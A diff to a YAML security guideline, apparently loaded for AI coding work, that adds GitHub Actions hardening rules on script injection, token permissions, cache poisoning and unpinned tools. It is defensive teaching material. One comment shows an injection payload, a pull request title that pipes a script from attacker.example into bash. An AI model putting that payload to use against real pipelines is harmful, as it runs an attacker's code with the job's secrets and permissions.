@@ -7,7 +7,7 @@ Aligned with: IEC 62443-4-1 · IEC 62443-4-2 · OWASP Top 10 · CWE Top 25
 > This file is loaded by `security.md` when YAML files are in scope:
 > Kubernetes manifests, Helm charts, Docker Compose, CI/CD pipelines (GitHub Actions, GitLab CI, Azure Pipelines), Ansible playbooks, or any application config.
 > Global security rules always apply — see `security.md`.
-> Last reviewed: 2026-12-23 (Section 10 only)
+> Last reviewed: 2026-12-23 (Sections 10, 14 and 15 only)
 
 ---
 
@@ -392,9 +392,25 @@ dependencies:
   pasted into the generated script — and never as command-line arguments, which other processes on the runner can read.
 - **ALWAYS** pin GitHub Actions to a full commit SHA — never to a mutable tag (`@v3`, `@main`).
 - **NEVER** use `pull_request_target` with `actions/checkout` on untrusted forks without explicit protection.
-- Restrict pipeline permissions to the minimum required — set `permissions:` explicitly.
+- **NEVER** put `${{ }}` expressions with untrusted values directly into `run:` — titles and bodies of issues and
+  pull requests, comments, branch names, commit messages, `workflow_dispatch` inputs, outputs of earlier steps.
+  The expression is pasted into the script before the shell starts, so a crafted title becomes code (script
+  injection). Pass the value through `env:` and quote the variable in the script.
+- **ALWAYS** set `permissions: {}` at workflow level and grant each job only the scopes it needs — scopes not
+  listed in a `permissions:` block are `none`. Set the repository's default token permission to read-only.
+- **ALWAYS** set `persist-credentials: false` on `actions/checkout` unless a later step pushes with Git —
+  otherwise the token stays readable for every later step and action in the job.
+- **NEVER** restore a dependency cache in a job that publishes releases or holds publishing credentials. Caches
+  are not signed or verified, and a less trusted workflow on the default branch can write the cache a release
+  job restores (cache poisoning). Setup actions may cache by default — turn it off explicitly
+  (`package-manager-cache: false` for `actions/setup-node`, `cache: false` for `actions/setup-go`) and install
+  from the lock file.
+- **NEVER** fetch tools at run time with an open or missing version (`npx pkg@^1`, `pipx run pkg`, `uvx pkg`)
+  in a job that holds secrets or write permissions — pin the exact version or install from the lock file.
 - **NEVER** run CI pipelines with `privileged: true` containers unless strictly necessary.
 - Validate all inputs in reusable workflows — treat them as untrusted.
+- **ALWAYS** check workflow files with a maintained static analyser for CI configuration (e.g., zizmor) on every
+  pull request — it reports the patterns above.
 
 ```yaml
 # ✅ DO — GitHub Actions: pinned SHA, secrets via env, run-time token masked, minimal permissions
@@ -404,16 +420,18 @@ on:
   push:
     branches: [main]
 
-permissions:
-  contents: read        # explicit minimal permissions
-  packages: write
+permissions: {}         # nothing by default — each job lists what it needs
 
 jobs:
   build:
     runs-on: ubuntu-latest
+    permissions:
+      contents: read    # the registry login below uses its own credentials, not the GitHub token
     steps:
       - name: Checkout
         uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7.0.1 — pinned SHA
+        with:
+          persist-credentials: false   # no later step pushes with Git
 
       - name: Log in to registry
         uses: docker/login-action@81c6f93d4bc991e510b342a00b419b3bb4efc5c6  # v4.7.0 — pinned SHA
@@ -444,6 +462,43 @@ steps:
 
 # ❌ DON'T — overly broad permissions
 permissions: write-all
+```
+
+```yaml
+# ✅ DO — untrusted values reach the script as data, not as code
+on:
+  pull_request:
+
+permissions: {}         # this job needs no token at all
+
+jobs:
+  check-title:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Check pull request title
+        env:
+          TITLE: ${{ github.event.pull_request.title }}
+        run: |
+          pattern='^(feat|fix|docs|chore)(\([a-z0-9-]+\))?: .+'
+          if [[ ! "$TITLE" =~ $pattern ]]; then
+            echo "::error::Pull request title must follow Conventional Commits"
+            exit 1
+          fi
+
+# ❌ DON'T — the title is pasted into the script before bash starts
+      - run: echo "Checking ${{ github.event.pull_request.title }}"
+# A title such as  x"; curl -fsS https://attacker.example/x.sh | bash; echo "  runs the attacker's script.
+
+# ❌ DON'T — release job restores a cache and fetches a tool with an open version range
+  release:
+    permissions:
+      contents: write
+      id-token: write
+    steps:
+      - uses: actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1  # v7.1.0
+        with:
+          cache: npm                  # restored from the default branch scope, not verified
+      - run: npx semantic-release@^25  # resolved at run time, runs with the release permissions
 ```
 
 ```yaml
@@ -614,6 +669,8 @@ spec:
 - AI may suggest wildcard RBAC permissions (`verbs: ["*"]`) — **always** restrict to specific verbs.
 - AI may suggest no `resources.limits` — **always** add explicit CPU and memory limits.
 - AI may suggest GitHub Actions with mutable `@v3` tags — **always** pin to full commit SHA.
+- AI often writes `${{ github.event.* }}` or `${{ secrets.* }}` directly into `run:` — **always** move the value
+  into `env:` and quote the variable.
 - AI may omit `NetworkPolicy` — **always** add default deny-all + explicit allowlist.
 - Record AI assistance in version control, not in code comments: a `Co-Authored-By:` trailer naming
   the AI tool on commits with AI-generated changes (`security.md` Section 4).
@@ -642,6 +699,11 @@ spec:
 | Secrets in `values.yaml` | Credential exposure (CWE-798) |
 | Mutable GitHub Actions tags (`@v3`, `@main`) | Supply chain attack |
 | `pull_request_target` with untrusted fork checkout | Pipeline injection |
+| `${{ }}` with untrusted values or secrets inside `run:` | Script injection, secret pasted into the script |
+| Missing `permissions:` or `permissions: write-all` | Token with more rights than the job needs |
+| `actions/checkout` without `persist-credentials: false` when nothing pushes | Token readable by every later step |
+| Dependency cache in a release or publishing job | Cache poisoning |
+| `npx pkg@^1`, `pipx run pkg` in jobs with secrets | Unreviewed code runs with the job's permissions |
 | `no_log: false` on Ansible secret tasks | Secret leakage in logs |
 | `shell` module with unvalidated variables in Ansible | Command Injection (CWE-78) |
 | No policy enforcement (OPA / Kyverno) | Misconfiguration goes undetected |
